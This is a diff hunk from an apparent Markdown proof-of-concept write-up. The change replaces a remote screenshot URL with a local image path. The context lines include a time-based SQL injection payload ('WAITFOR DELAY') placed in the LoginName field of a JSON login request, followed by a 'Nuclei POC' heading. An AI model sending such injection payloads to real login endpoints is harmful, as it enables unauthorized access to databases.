@@ -26,7 +26,7 @@ Connection: close
 {"LoginName":"1001' WAITFOR DELAY '0:0:3'-- znSL","password":"123456"}
 ```
 
-![image-20240628170742181](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406281707254.png)
+![image-20240628170742181](images/rlxU7202406281707254.png)
 
 ### Nuclei POC
 
